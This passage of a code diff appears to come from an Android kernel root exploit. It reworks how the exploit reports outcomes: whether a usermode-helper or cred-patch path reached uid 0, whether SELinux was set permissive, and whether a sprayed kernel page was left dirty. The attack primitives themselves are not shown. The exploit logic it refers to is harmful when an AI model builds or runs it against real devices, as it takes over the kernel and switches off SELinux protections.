+   *   ROOT_VERDICT=UMH_UNCONFIRMED  rc 2  the kernel execve succeeded
+   *                                       (umh_root_done) but no verified
+   *                                       RESULT was obtained. The root path
+   *                                       was taken, so this is NOT success:
+   *                                       no ROOT 成功 line, non-zero rc.
+   *   ROOT_VERDICT=FALLBACK_SU_VERIFIED rc 0
+   *                                       cred-patch child reached uid 0 AND
+   *                                       the child proved a usable su
+   *                                       (root_su_verified), or magica
+   *                                       stages completed (root_magica_done).
+   *   ROOT_VERDICT=FAILED           rc 1  everything else.
+   *   ROOT_VERDICT=UMH_PAGE_DIRTY   rc 11 round 32 (UMH-F1), tightened by
+   *                                       round 35 (UMH-F1c): ANY failure after
+   *                                       a worklist link attempt leaves the
+   *                                       sprayed page DIRTY (linked stays 1,
+   *                                       SELinux kept permissive, pwq counters
+   *                                       NOT rolled back, script left in
+   *                                       place). NEVER success; REBOOT; no fallback.
+   *
+   * setenforce_ret==0 means only "SELinux is permissive": GHOSTLOCK_KEEP_
+   * ENFORCING=1 skips the write and still leaves it 0. It is diagnostic and
+   * NEVER proof of root (AUDIT H-2/M-2). The ROOT_VERDICT= token is printed
+   * as the first thing on its own line so tools/start.sh can grep the new
+   * log segment; the wording of ROOT 成功 is kept byte-identical for existing
+   * log readers.
+   */
+  if (umh_root_verified) {
+    /* install_umh_root returned 1: script RESULT observed + enforce matched. */
+    pr_success("ROOT_VERDICT=UMH_VERIFIED\n");
+    pr_success("ROOT 成功 (UMH script RESULT verified)\n");
+    pin_pages_resident_forever("UMH_VERIFIED: pin sprayed page until reboot");
     return 0;
   }
+  if (umh_root_done) {
+    /* The kernel execve succeeded and the script owns the root path (the
+     * cred-patch fallback must not have run), but no verified RESULT was
+     * observed within the bounded wait. Trust nothing: report the miss. */
+    pr_warning("ROOT_VERDICT=UMH_UNCONFIRMED\n");
+    pr_warning("UMH root unconfirmed: execve succeeded but no verified "
+               "script RESULT (umh_root_verified=0) — NOT counting as root "
+               "success; check the script RESULT / su -c id before trusting "
+               "this run\n");
+    fsync(STDERR_FILENO);
+    pin_pages_resident_forever("UMH_UNCONFIRMED: pin sprayed page until reboot");
+    return 2;
+  }
   if (root_child_done && root_uid_after == 0 &&
-      (root_magica_done || setenforce_ret == 0)) {
+      (root_magica_done || root_su_verified)) {
+    pr_success("ROOT_VERDICT=FALLBACK_SU_VERIFIED\n");
     pr_success("ROOT 成功\n");
     /*
      * Magica jailbreak mode (KernelSU PR #3268) runs inside the root child
@@ -1101,7 +1396,7 @@ aso_after_kaslr:
      *   GHOSTLOCK_EMBED_SU=1              → embedded su (default off)
      *   GHOSTLOCK_WALLPAPER=1             → wallpaper (default off)
      *   GHOSTLOCK_KEEP_MODULE=1           → keep .ko file (default off)
-     *   GHOSTLOCK_MAGICA_SOFT_REBOOT=0    → skip soft reboot
+     *   GHOSTLOCK_MAGICA_SOFT_REBOOT=1    → enable soft reboot (default off)
      */
     return 0;
   }
@@ -1119,8 +1414,13 @@ aso_after_kaslr:
    * the kernel is still dirty (restore_real_fops_or_park already handled that),
    * and leave the repair decision to code that can still act.
    */
-  pr_warning("ROOT 失败 (slide polluted_attempts=%d, cfi_step=%d)\n",
-             slide_polluted_attempts, cfi_last_step);
+  pr_warning("ROOT_VERDICT=FAILED\n");
+  pr_warning("ROOT 失败 (slide polluted_attempts=%d, cfi_step=%d, "
+             "umh_root_done=%d umh_root_verified=%d root_child_done=%d "
+             "root_su_verified=%d root_magica_done=%d setenforce_ret=%d)\n",
+             slide_polluted_attempts, cfi_last_step, umh_root_done,
+             umh_root_verified, root_child_done, root_su_verified,
+             root_magica_done, setenforce_ret);
   fsync(STDERR_FILENO);
   if (slide_polluted_attempts > 0) {
     /*
